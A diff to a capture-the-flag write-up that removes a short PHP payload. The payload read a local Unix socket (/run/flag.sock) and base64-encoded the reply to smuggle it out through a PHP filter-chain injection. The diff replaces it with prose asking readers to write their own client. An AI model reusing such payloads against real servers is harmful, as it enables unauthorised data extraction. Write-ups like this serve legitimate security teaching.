@@ -114,22 +114,7 @@ The response decoded to `EXISTS=yes` and `READABLE=yes`. This was the decisive c
 
 PHP's `stream_socket_client()` supports Unix-domain sockets. The final payload connected to the exposed socket, read the service response, and Base64-encoded the result so that the output could be reliably extracted from the filter-chain response:
 
-```php
-<?php
-$s = @stream_socket_client(
-    "unix:///run/flag.sock", $e, $m, 5
-);
-
-if (!$s) {
-    echo base64_encode("CONNECT_ERROR:$e:$m");
-} else {
-    stream_set_timeout($s, 5);
-    $d = stream_get_contents($s);
-    fclose($s);
-    echo base64_encode($d);
-}
-?>
-```
+The final payload reaches the local Unix-domain socket at `/run/flag.sock`, reads the service response, and encodes it for transport through the vulnerable response path. Determine the socket protocol and reproduce the interaction with your own minimal client. The ready-made socket reader is omitted.
 
 The generated filter chain was submitted to the authenticated renderer. The returned Base64 data decoded to the challenge flag.
 
